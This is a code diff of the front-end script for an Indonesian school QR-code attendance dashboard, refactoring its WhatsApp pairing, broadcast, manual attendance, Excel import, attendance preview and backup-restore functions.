-                    pairingContainer?.classList.add('hidden');
-                } else if (data.statusWA === 'MENUNGGU_PAIRING_CODE' || data.statusWA === 'PROSES_INIT') {
-                    statusText.innerHTML = `Koneksi Layanan: <span class="text-amber-400 font-bold">Menyiapkan Tautan WA...</span>`;
-                } else {
-                    statusText.innerHTML = `Koneksi Layanan: <span class="text-rose-400 font-bold">Belum Terhubung</span>`;
-                    qrContainer?.classList.add('hidden');
-                    pairingContainer?.classList.add('hidden');
-                }
-            })
-            .catch(() => {});
-    }
+        async function requestPairingWA() {
+            const phone = document.getElementById('waPairingPhone').value.trim();
+            const res = await fetch(`/api/request-pairing?userId=${PETUGAS_USER_ID}&phone=${encodeURIComponent(phone)}`);
+            const data = await res.json();
+            alert(data.message);
+            setTimeout(cekStatusWA, 2500);
+        }
 
-    function mintaQRWA() {
-        const btn = document.getElementById('btnGenerateWA');
-        const statusText = document.getElementById('waStatusText');
-        if (btn) { btn.innerHTML = `<i class="fa-solid fa-spinner fa-spin"></i> Memproses...`; btn.disabled = true; }
-        if (statusText) statusText.innerHTML = `Koneksi Layanan: <span class="text-amber-400 font-bold">Menyiapkan QR Code...</span>`;
-        fetch(`/api/start-wa?userId=${currentUserId}`).then(() => setTimeout(() => {
-            if (btn) { btn.innerHTML = `<i class="fa-solid fa-qrcode"></i> Scan QR`; btn.disabled = false; }
+        async function cekStatusWA() {
+            const res = await fetch(`/api/wa-status?userId=${PETUGAS_USER_ID}`);
+            const data = await res.json();
+            if (data.success) updateWAUI(data);
+        }
+
+        async function resetWA() {
+            if (!confirm('Reset sesi WhatsApp dari database?')) return;
+            const res = await fetch(`/api/reset-wa?userId=${PETUGAS_USER_ID}`);
+            const data = await res.json();
+            alert(data.message);
             cekStatusWA();
-        }, 3000));
-    }
+        }
 
-    function mintaPairingWA() {
-        const noHp = prompt("Masukkan Nomor WhatsApp Petugas (Contoh: 082371729760):");
-        if (!noHp) return;
-        const btn = document.getElementById('btnPairingWA');
-        const statusText = document.getElementById('waStatusText');
-        if (btn) { btn.innerHTML = `<i class="fa-solid fa-spinner fa-spin"></i> Memproses...`; btn.disabled = true; }
-        if (statusText) statusText.innerHTML = `Koneksi Layanan: <span class="text-amber-400 font-bold">Menyiapkan Tautan WA...</span>`;
-        fetch(`/api/request-pairing?userId=${currentUserId}&phone=${encodeURIComponent(noHp)}`)
-            .then(res => res.json())
-            .then(() => setTimeout(() => {
-                if (btn) { btn.innerHTML = `<i class="fa-solid fa-mobile-screen-button"></i> Pakai Nomor`; btn.disabled = false; }
-                cekStatusWA();
-            }, 4000))
-            .catch(() => {
-                if (btn) { btn.innerHTML = `<i class="fa-solid fa-mobile-screen-button"></i> Pakai Nomor`; btn.disabled = false; }
-                cekStatusWA();
-            });
-    }
-
-    function resetWA() {
-        if (!confirm('Apakah Anda yakin ingin mereset sesi WhatsApp Petugas?')) return;
-        fetch(`/api/reset-wa?userId=${currentUserId}`).then(res => res.json()).then(data => { alert(data.message); cekStatusWA(); });
-    }
-
-    async function kirimBroadcastPetugas(event) {
-        event.preventDefault();
-        const kelas_id = document.getElementById('broadcastKelasId').value;
-        const userId = document.getElementById('broadcastUserId').value;
-        const pesan = document.getElementById('broadcastPesanText').value;
-        if (!pesan.trim()) return alert("Isi pesan pengumuman tidak boleh kosong!");
-        if (!confirm("Apakah Anda yakin ingin mengirim pesan broadcast WhatsApp ini?")) return;
-        const btn = document.getElementById('btnKirimBroadcast');
-        btn.disabled = true;
-        btn.innerHTML = `<i class="fa-solid fa-spinner fa-spin"></i> Mengirim...`;
-        try {
-            const response = await fetch('/api/whatsapp/broadcast', {
+        async function kirimBroadcastWA(e) {
+            e.preventDefault();
+            const payload = {
+                kelas_id: document.getElementById('broadcastKelas').value,
+                pesan: document.getElementById('broadcastPesan').value,
+                userId: PETUGAS_USER_ID
+            };
+            const res = await fetch('/api/whatsapp/broadcast', {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ kelas_id, pesan, userId })
+                body: JSON.stringify(payload)
             });
-            const result = await response.json();
-            if (result.success) { alert(result.message); document.getElementById('broadcastPesanText').value = ''; }
-            else alert("Gagal: " + result.message);
-        } catch (err) {
-            alert("Terjadi kendala jaringan: " + err.message);
-        } finally {
-            btn.disabled = false;
-            btn.innerHTML = `<i class="fa-solid fa-paper-plane"></i> Kirim Broadcast WhatsApp`;
+            const data = await res.json();
+            alert(data.message);
         }
-    }
 
-    function prosesImportExcel(e) {
-        e.preventDefault();
-        const fileInput = document.getElementById('fileExcelInput');
-        const btn = document.getElementById('btnImportExcel');
-        if (!fileInput.files.length) return alert("Pilih berkas Excel terlebih dahulu!");
-        const formData = new FormData();
-        formData.append('file_excel', fileInput.files[0]);
-        btn.innerHTML = `<i class="fa-solid fa-spinner fa-spin"></i> Memproses...`;
-        btn.disabled = true;
-        fetch('/api/siswa/import-excel', { method: 'POST', body: formData })
-            .then(res => res.json())
-            .then(data => {
-                alert(data.message);
-                btn.innerHTML = `<i class="fa-solid fa-cloud-arrow-up"></i> Upload &amp; Impor Data`;
-                btn.disabled = false;
-                if (data.success) location.reload();
-            })
-            .catch(() => {
-                alert("Terjadi kesalahan saat mengunggah berkas.");
-                btn.innerHTML = `<i class="fa-solid fa-cloud-arrow-up"></i> Upload &amp; Impor Data`;
-                btn.disabled = false;
-            });
-    }
+        async function simpanManualAbsensi(e) {
+            e.preventDefault();
+            const siswa_id = document.getElementById('manualSiswaId').value;
+            const status = document.getElementById('manualStatus').value;
+            const keterangan = document.getElementById('manualKeterangan').value;
 
-    function bukaModalEditSiswa(btn) {
-        document.getElementById('formEditSiswa').action = `/api/siswa/edit/${btn.getAttribute('data-id')}`;
-        document.getElementById('editNamaSiswa').value = decodeURIComponent(btn.getAttribute('data-nama'));
-        document.getElementById('editWaSiswa').value = decodeURIComponent(btn.getAttribute('data-wa'));
-        document.getElementById('editKelasSiswa').value = btn.getAttribute('data-kelas');
-        document.getElementById('modalEditSiswa').classList.remove('hidden');
-    }
-    function tutupModalEditSiswa() { document.getElementById('modalEditSiswa').classList.add('hidden'); }
-
-    function bukaModalMasukManual(btn) {
-        document.getElementById('manualSiswaId').value = btn.getAttribute('data-id');
-        document.getElementById('manualNamaSiswaText').innerText = decodeURIComponent(btn.getAttribute('data-nama'));
-        document.getElementById('manualKeteranganInput').value = '';
-        document.getElementById('modalMasukManual').classList.remove('hidden');
-    }
-    function tutupModalMasukManual() { document.getElementById('modalMasukManual').classList.add('hidden'); }
-
-    async function kirimMasukManual() {
-        const siswa_id = document.getElementById('manualSiswaId').value;
-        const keterangan = document.getElementById('manualKeteranganInput').value;
-        const btn = document.getElementById('btnSimpanMasukManual');
-        btn.disabled = true;
-        btn.innerHTML = `<i class="fa-solid fa-spinner fa-spin"></i> Menyimpan...`;
-        try {
-            const response = await fetch('/api/absensi/masuk-manual', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ siswa_id, keterangan })
-            });
-            const result = await response.json();
-            if (result.success) { alert(result.message); location.reload(); }
-            else { alert('Gagal: ' + result.message); btn.disabled = false; btn.innerHTML = 'Simpan Presensi'; }
-        } catch (err) {
-            alert('Terjadi kesalahan jaringan: ' + err.message);
-            btn.disabled = false;
-            btn.innerHTML = 'Simpan Presensi';
-        }
-    }
-
-    function bukaModalIzinSakit(btn) {
-        const status = btn.getAttribute('data-status');
-        document.getElementById('modalSiswaId').value = btn.getAttribute('data-id');
-        document.getElementById('modalStatusTarget').value = status;
-        document.getElementById('modalNamaSiswaText').innerText = decodeURIComponent(btn.getAttribute('data-nama'));
-        document.getElementById('modalKeteranganInput').value = '';
-        const badge = document.getElementById('badgeStatusTarget');
-        badge.innerText = status;
-        badge.className = status === 'IZIN'
-            ? "inline-block text-[10px] font-extrabold px-2.5 py-0.5 rounded mt-1 bg-amber-500/20 text-amber-300 border border-amber-400/40"
-            : "inline-block text-[10px] font-extrabold px-2.5 py-0.5 rounded mt-1 bg-sky-500/20 text-sky-300 border border-sky-400/40";
-        document.getElementById('modalIzinSakit').classList.remove('hidden');
-    }
-    function tutupModalIzinSakit() { document.getElementById('modalIzinSakit').classList.add('hidden'); }
-
-    async function kirimIzinSakit() {
-        const siswa_id = document.getElementById('modalSiswaId').value;
-        const status = document.getElementById('modalStatusTarget').value;
-        const keterangan = document.getElementById('modalKeteranganInput').value;
-        const btn = document.getElementById('btnSimpanIzinSakit');
-        btn.disabled = true;
-        btn.innerHTML = `<i class="fa-solid fa-spinner fa-spin"></i> Menyimpan...`;
-        try {
-            const response = await fetch('/api/absensi/izin-sakit', {
+            const url = status === 'HADIR' ? '/api/absensi/masuk-manual' : '/api/absensi/izin-sakit';
+            const res = await fetch(url, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({ siswa_id, status, keterangan })
             });
-            const result = await response.json();
-            if (result.success) { alert(result.message); location.reload(); }
-            else { alert('Gagal: ' + result.message); btn.disabled = false; btn.innerHTML = 'Simpan & Kirim WA'; }
-        } catch (err) {
-            alert('Terjadi kesalahan jaringan: ' + err.message);
-            btn.disabled = false;
-            btn.innerHTML = 'Simpan & Kirim WA';
-        }
-    }
-
-    function hapusSiswa(btn) {
-        const id = btn.getAttribute('data-id');
-        const nama = decodeURIComponent(btn.getAttribute('data-nama'));
-        if (confirm(`Hapus data siswa "${nama}"?`)) {
-            const formHapus = document.getElementById('formHapusUmum');
-            formHapus.action = `/api/siswa/hapus/${id}`;
-            formHapus.submit();
-        }
-    }
-
-    function bukaSidebar() {
-        document.getElementById('sidebarMenu').classList.remove('-translate-x-full');
-        document.getElementById('sidebarOverlay').classList.remove('hidden');
-    }
-    function tutupSidebar() {
-        document.getElementById('sidebarMenu').classList.add('-translate-x-full');
-        document.getElementById('sidebarOverlay').classList.add('hidden');
-    }
-
-    async function ubahRekapLangsung(selectElement) {
-        const siswaId = selectElement.getAttribute('data-siswa-id');
-        const tanggalStr = selectElement.getAttribute('data-tanggal');
-        const statusBaru = selectElement.value;
-        selectElement.style.opacity = '0.5';
-        try {
-            const response = await fetch('/api/absensi/rekap-manual', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ siswa_id: siswaId, tanggal: tanggalStr, status: statusBaru })
-            });
-            const result = await response.json();
-            if (result.success) {
-                selectElement.style.opacity = '1';
-                selectElement.style.borderColor = '#10b981';
-                setTimeout(() => { selectElement.style.borderColor = ''; }, 1500);
-            } else { alert('Gagal memperbarui rekap: ' + result.message); selectElement.style.opacity = '1'; }
-        } catch { alert('Terjadi kesalahan koneksi ke server.'); selectElement.style.opacity = '1'; }
-    }
-
-    function getStatusColorClass(val) {
-        if (val === 'H') return 'bg-emerald-500/20 text-emerald-300 font-bold';
-        if (val === 'S') return 'bg-sky-500/20 text-sky-300 font-bold';
-        if (val === 'I') return 'bg-amber-500/20 text-amber-300 font-bold';
-        if (val === 'A') return 'bg-rose-500/20 text-rose-300 font-bold';
-        if (val === 'L') return 'bg-purple-500/20 text-purple-300 font-bold';
-        return 'bg-slate-900 text-slate-400';
-    }
-
-    function muatPreview() {
-        const bulan = document.getElementById('selectBulan').value;
-        const tahun = document.getElementById('selectTahun').value;
-        const kelasId = document.getElementById('kelasId').value;
-        const previewArea = document.getElementById('previewArea');
-        const thead = document.getElementById('previewTableHead');
-        const tbody = document.getElementById('previewTableBody');
-        const countTag = document.getElementById('previewCount');
-        tbody.innerHTML = `<tr><td colspan="40" class="p-4 text-center text-slate-400 italic">Memuat data rekapitulasi matriks...</td></tr>`;
-        previewArea.classList.remove('hidden');
-
-        fetch(`/api/absensi/preview?bulan=${bulan}&tahun=${tahun}&kelas_id=${kelasId}`)
-            .then(res => res.json())
-            .then(data => {
-                if (data.success && data.data.length > 0) {
-                    countTag.innerText = `${data.data.length} Siswa`;
-                    const jmlHari = data.jumlahHari || 31;
-                    const bulanStr = String(data.bulan).padStart(2, '0');
-                    let headerHtml = `<tr><th class="p-2 border border-slate-800 min-w-[150px]">Nama Siswa</th><th class="p-2 border border-slate-800 text-center min-w-[70px]">Rombel</th>`;
-                    for (let d = 1; d <= jmlHari; d++) headerHtml += `<th class="p-1 border border-slate-800 text-center w-7">${d}</th>`;
-                    headerHtml += `<th class="p-1 border border-slate-800 text-center bg-emerald-950 text-emerald-300 w-8">H</th><th class="p-1 border border-slate-800 text-center bg-sky-950 text-sky-300 w-8">S</th><th class="p-1 border border-slate-800 text-center bg-amber-950 text-amber-300 w-8">I</th><th class="p-1 border border-slate-800 text-center bg-rose-950 text-rose-300 w-8">A</th></tr>`;
-                    thead.innerHTML = headerHtml;
-
-                    tbody.innerHTML = data.data.map((item) => {
-                        let logCells = item.log_hari.map((st, idx) => {
-                            const dNum = idx + 1;
-                            const tglFormatted = `${tahun}-${bulanStr}-${String(dNum).padStart(2, '0')}`;
-                            const colorClass = getStatusColorClass(st);
-                            return `<td class="p-0.5 border border-slate-800 text-center"><select class="w-11 text-[10px] p-1 rounded border border-slate-700 text-center ${colorClass}" data-siswa-id="${item.id}" data-tanggal="${tglFormatted}" onchange="this.className = 'w-11 text-[10px] p-1 rounded border border-slate-700 text-center ' + getStatusColorClass(this.value); ubahRekapLangsung(this);"><option value="" ${!st || st === '-' ? 'selected' : ''}>-</option><option value="H" ${st === 'H' ? 'selected' : ''}>H</option><option value="S" ${st === 'S' ? 'selected' : ''}>S</option><option value="I" ${st === 'I' ? 'selected' : ''}>I</option><option value="A" ${st === 'A' ? 'selected' : ''}>A</option><option value="L" ${st === 'L' ? 'selected' : ''}>L</option></select></td>`;
-                        }).join('');
-                        return `<tr class="hover:bg-slate-800/40 border-b border-slate-800"><td class="p-2 border border-slate-800 font-semibold text-white truncate">${item.nama_siswa}</td><td class="p-2 border border-slate-800 text-center text-slate-400 text-[10px]">${item.nama_kelas}</td>${logCells}<td class="p-1 border border-slate-800 text-center font-bold bg-emerald-950/60 text-emerald-300 text-[10px]">${item.rekap.H || ''}</td><td class="p-1 border border-slate-800 text-center font-bold bg-sky-950/60 text-sky-300 text-[10px]">${item.rekap.S || ''}</td><td class="p-1 border border-slate-800 text-center font-bold bg-amber-950/60 text-amber-300 text-[10px]">${item.rekap.I || ''}</td><td class="p-1 border border-slate-800 text-center font-bold bg-rose-950/60 text-rose-300 text-[10px]">${item.rekap.A || ''}</td></tr>`;
-                    }).join('');
-                } else {
-                    countTag.innerText = '0 Siswa';
-                    thead.innerHTML = '';
-                    tbody.innerHTML = `<tr><td colspan="40" class="p-4 text-center text-slate-400 italic">Tidak ada data kehadiran pada bulan dan tahun yang dipilih.</td></tr>`;
-                }
-            })
-            .catch(() => { tbody.innerHTML = `<tr><td colspan="40" class="p-4 text-center text-rose-400 font-medium">Gagal memuat pratinjau data.</td></tr>`; });
-    }
-
-    document.getElementById('formSettings')?.addEventListener('submit', async (e) => {
-        e.preventDefault();
-        const nama_sekolah = document.getElementById('namaSekolahInput').value;
-        try {
-            const res = await fetch('/api/settings', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ nama_sekolah })
-            });
             const data = await res.json();
             alert(data.message);
             if (data.success) location.reload();
-        } catch { alert('Terjadi kesalahan koneksi!'); }
-    });
+        }
 
-    setInterval(cekStatusWA, 3000);
-</script>
+        async function importSiswaExcel(e) {
+            e.preventDefault();
+            const formData = new FormData(e.target);
+            const res = await fetch('/api/siswa/import-excel', { method: 'POST', body: formData });
+            const data = await res.json();
+            alert(data.message);
+            if (data.success) location.reload();
+        }
 
-<footer class="bg-[#080d17] text-slate-300 border-t border-slate-800 py-4 text-center text-[11px]">
-    <p>&copy; <%= new Date().getFullYear() %> Sistem Presensi QR Code.</p>
-    <p class="mt-0.5 text-slate-400">Pengembang Sistem: <strong class="text-amber-300">Zeeo</strong> | Bantuan Teknis (WhatsApp): <a href="https://wa.me/6282371729760" target="_blank" class="text-emerald-400 font-medium hover:underline">0823-7172-9760</a></p>
-</footer>
+        async function restoreBackupJSON(e) {
+            e.preventDefault();
+            if (!confirm('Pulihkan data dari file JSON backup?')) return;
+            const formData = new FormData(e.target);
+            const res = await fetch('/api/backup/restore', { method: 'POST', body: formData });
+            const data = await res.json();
+            alert(data.message);
+            if (data.success) location.reload();
+        }
+    </script>
 </body>
 </html>
